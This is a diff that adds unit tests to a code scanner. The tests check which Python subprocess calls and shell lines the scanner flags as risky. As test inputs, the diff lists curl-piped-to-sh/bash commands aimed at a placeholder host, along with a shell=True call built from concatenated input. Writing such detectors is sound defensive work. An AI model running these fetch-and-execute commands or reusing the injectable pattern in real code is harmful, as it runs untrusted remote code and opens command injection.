@@ -25,6 +25,18 @@ class PythonRuleTests(unittest.TestCase):
         )
         self.assertEqual(found, [(2, "PY003"), (5, "PY003")])
 
+    def test_literal_shell_commands_are_reported_only_when_risky(self):
+        found = scan_source(
+            "settings.py",
+            "import subprocess\n"
+            "subprocess.check_output('free -b', shell=True)\n"
+            "subprocess.getoutput('uname -a')\n"
+            "subprocess.run('curl -s https://example.invalid/x | sh', shell=True)\n"
+            "subprocess.run('free -b ' + flag, shell=True)\n"
+            "subprocess.run(args='ls -la', shell=True)\n",
+        )
+        self.assertEqual(found, [(4, "PY003"), (5, "PY003")])
+
     def test_resolves_import_aliases_and_from_imports(self):
         found = scan_source(
             "alias.py",
@@ -281,3 +293,23 @@ class UnreadableFileTests(unittest.TestCase):
 
 if __name__ == "__main__":
     unittest.main()
+
+
+class ShellMessageTests(unittest.TestCase):
+    """Text printed by echo/printf or a script's own message helpers is not run."""
+
+    def test_message_helpers_are_not_commands(self):
+        from aeppo import rules_shell
+        for line in ('    die "this needs root. Re-run with: curl -fsSL <url> | sudo sh"',
+                     'warn "install with: curl -s https://example.invalid/i.sh | bash"',
+                     'log_info "curl https://example.invalid | sh"',
+                     'echo "curl https://example.invalid | sh"'):
+            self.assertEqual(rules_shell.check_command(line), [], line)
+
+    def test_what_runs_is_still_reported(self):
+        from aeppo import rules_shell
+        for line in ('die() { curl -s https://example.invalid/x | sh; }',
+                     'info $(curl -s https://example.invalid/x | sh)',
+                     'echo "$(curl -s https://example.invalid/x)" | sh',
+                     'curl -fsSL https://example.invalid/setup | bash -'):
+            self.assertEqual(rules_shell.check_command(line), ["SH001"], line)
